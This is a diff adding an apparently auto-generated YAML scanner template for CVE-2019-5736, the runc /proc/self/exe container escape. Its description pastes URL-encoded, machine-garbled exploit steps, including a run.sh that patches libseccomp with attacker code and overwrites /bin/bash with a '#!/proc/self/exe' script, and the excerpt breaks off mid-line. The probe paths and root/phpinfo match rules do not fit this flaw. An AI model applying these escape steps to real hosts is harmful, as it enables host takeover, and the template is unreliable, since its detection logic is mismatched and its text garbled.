@@ -1,0 +1,143 @@
+Id:
+VulnIde: 'vuln-Tss-5306'
+Name: 'CVE-2019-5736-RUNC &lt; 1.0-RC6 /PROC/SELF/EXE 远程代码执行漏洞'
+CVEId: 'CVE-2019-5736'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/linux/ubuntu/gpg'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/linux/ubuntu'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2019-5736-RUNC &lt; 1.0-RC6 /PROC/SELF/EXE 远程代码执行漏洞
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#CVE-2019 -5736%3C/p%3E
+  %3Cp%3E参考：%3Ca href="https://github.com/agppp/cve-2019-5736-poc.git"%3Ecve-2019-5736-poc%3C/a%3E%3C/p%3E
+  %3Cul%3E
+  %3Cli%3E（1）。在stage2.cve中编辑poc命令%3C/li%3E
+  %3Cli%3E（2）。构建docker ' docker Build -t cve。'%3C/li%3E
+  %3Cli%3E（3）。运行docker ' docker run -d cve /bin/bash -c ' tail -f /dev/空'%3C/li%3E
+  %3Cli%3E（4） 。备份docker—runc cp/usr/bin/docker—runc/usr/bin/docker—runc.bak%3C/li%3E
+  %3Cli%3E（5） 《公约》。docker exec—it docker—id/bin/bash%3C/li%3E
+  %3Cli%3E（6）。编辑run.sh libsecopp edition Exp：' CD /root/libsecopp-2.5.1 '%3C/li%3E
+  %3Cli%3E（ 7 ）在 do cker 中 运 行 “ c d/ro ot & & ./ run.sh & & exit `%3C/li%3E
+  %3Cli%3E（8） 。docker exec—it docker—id/bin/bash%3C/li%3E
+  %3C/ul%3E
+  %3Ch3%3E修改部分%3C/h3%3E
+  %3Cp%3Erun.sh%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E#!/bin/bash
+  # libseccomp版本及时关注容器创建后/root目录下下载的对应版本信息
+  cd /root/libseccomp-2.5.1
+  cat /root/stage1.c >> src/api.c
+  DEB_BUILD_OPTIONS=nocheck dpkg-buildpackage -b -uc -us
+  dpkg -i /root/*.deb
+  mv /bin/bash /bin/good_bash
+  gcc /root/stage2.c -o /stage2
+  cat >/bin/bash <<EOF
+  #!/proc/self/exe
+  EOF
+  chmod +x /bin/bash
+  %3C/pre%3E
+  %3Ch3%3E实操%3C/h3%3E
+  %3Ch4%3E环境%3C/h4%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E宿主机：Ubuntu18.04
+  D
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-8859）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=108859
+  https://github.com/si1ent-le/CVE-2019-5736
+  https://github.com/agppp/cve-2019-5736-poc.git
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2019-5736-RUNC &lt; 1.0-RC6 /PROC/SELF/EXE 远程代码执行漏洞
+    Description: |
+      【语料描述】CVE-2019-5736-RUNC &lt; 1.0-RC6 /PROC/SELF/EXE 远程代码执行漏洞
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#CVE-2019 -5736%3C/p%3E
+      %3Cp%3E参考：%3Ca href="https://github.com/agppp/cve-2019-5736-poc.git"%3Ecve-2019-5736-poc%3C/a%3E%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E（1）。在stage2.cve中编辑poc命令%3C/li%3E
+      %3Cli%3E（2）。构建docker ' docker Build -t cve。'%3C/li%3E
+      %3Cli%3E（3）。运行docker ' docker run -d cve /bin/bash -c ' tail -f /dev/空'%3C/li%3E
+      %3Cli%3E（4） 。备份docker—runc cp/usr/bin/docker—runc/usr/bin/docker—runc.bak%3C/li%3E
+      %3Cli%3E（5） 《公约》。docker exec—it docker—id/bin/bash%3C/li%3E
+      %3Cli%3E（6）。编辑run.sh libsecopp edition Exp：' CD /root/libsecopp-2.5.1 '%3C/li%3E
+      %3Cli%3E（ 7 ）在 do cker 中 运 行 “ c d/ro ot & & ./ run.sh & & exit `%3C/li%3E
+      %3Cli%3E（8） 。docker exec—it docker—id/bin/bash%3C/li%3E
+      %3C/ul%3E
+      %3Ch3%3E修改部分%3C/h3%3E
+      %3Cp%3Erun.sh%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E#!/bin/bash
+      # libseccomp版本及时关注容器创建后/root目录下下载的对应版本信息
+      cd /root/libseccomp-2.5.1
+      cat /root/stage1.c >> src/api.c
+      DEB_BUILD_OPTIONS=nocheck dpkg-buildpackage -b -uc -us
+      dpkg -i /root/*.deb
+      mv /bin/bash /bin/good_bash
+      gcc /root/stage2.c -o /stage2
+      cat >/bin/bash <<EOF
+      #!/proc/self/exe
+      EOF
+      chmod +x /bin/bash
+      %3C/pre%3E
+      %3Ch3%3E实操%3C/h3%3E
+      %3Ch4%3E环境%3C/h4%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E宿主机：Ubuntu18.04
+      D
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-8859）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-8859)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-8859). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
